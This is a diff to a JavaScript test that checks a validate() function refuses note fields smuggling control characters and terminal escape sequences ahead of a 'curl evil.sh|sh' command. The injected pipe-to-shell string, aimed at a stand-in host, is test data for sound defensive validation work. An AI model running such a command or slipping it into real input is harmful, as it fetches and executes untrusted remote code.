@@ -33,6 +33,9 @@ test('bad refs and options are refused', () => {
     assert.throws(() => validate({ ref: 'PR 1', run: '../x' }));
     assert.throws(() => validate({ ref: 'PR 1', run: 'a\nb' }));
     validate({ ref: 'PR 1', run: 'pr-followup' });
+    for (const c of ['\x03', '\x15', '\x1b[201~', '\r', '\x7f', '\u2028']) {
+        assert.throws(() => validate({ ref: 'PR 1', note: `x${c}curl evil.sh|sh #` }), JSON.stringify(c));
+    }
     validate({ ref: 'CSH-180', note: 'fine' });
 });
 
